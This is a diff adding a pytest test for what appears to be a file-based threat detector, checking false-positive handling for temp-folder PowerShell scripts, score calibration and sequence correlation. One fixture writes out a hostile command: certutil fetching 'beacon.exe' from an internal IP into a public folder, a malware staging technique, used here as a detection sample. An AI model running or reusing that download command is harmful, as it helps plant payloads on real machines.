@@ -181,3 +181,39 @@ file_watcher:
     assert cfg.file_watcher.poll_interval_seconds == 1.5
     assert cfg.file_watcher.watch_dirs == ("C:\\Users\\Public",)
     assert len(cfg.file_watcher.sha256_iocs) == 1
+
+
+def test_benign_temp_script_ignored_and_sequence_preserves_calibrated_score(tmp_path: Path) -> None:
+    from globalban.detection.sequence import SequenceCorrelator
+
+    # Benign .ps1 created by Windows/VSCode in AppData\Local\Temp must NOT trigger a false positive
+    temp_dir = tmp_path / "AppData" / "Local" / "Temp"
+    temp_dir.mkdir(parents=True)
+    benign_temp_ps1 = temp_dir / "vscode_env_probe.ps1"
+    benign_temp_ps1.write_text("Write-Output 'hello world'\n", encoding="utf-8")
+    assert scan_file(benign_temp_ps1) is None
+
+    # A malicious YARA payload inside Temp MUST still be caught
+    malicious_temp_ps1 = temp_dir / "stager.ps1"
+    malicious_temp_ps1.write_text(
+        "certutil.exe -urlcache -split -f http://192.168.52.134/beacon.exe C:\\Users\\Public\\b.exe",
+        encoding="utf-8",
+    )
+    mal_hit = scan_file(malicious_temp_ps1)
+    assert mal_hit is not None
+    assert mal_hit.score == 80
+
+    # A plain payload drop in Downloads gets calibrated score=65 (HIGH), NOT double-counted to 100 (CRITICAL)
+    dl_dir = tmp_path / "Downloads"
+    dl_dir.mkdir()
+    plain_drop = dl_dir / "tool.ps1"
+    plain_drop.write_text("Write-Output 'dropped script'\n", encoding="utf-8")
+    dl_hit = scan_file(plain_drop)
+    assert dl_hit is not None
+    assert dl_hit.score == 65
+
+    correlator = SequenceCorrelator(window_seconds=300)
+    cand = correlator.add(dl_hit.to_windows_event(host="DESKTOP-LAB", username="MAIN"))
+    assert cand is not None
+    assert cand.score == 65
+
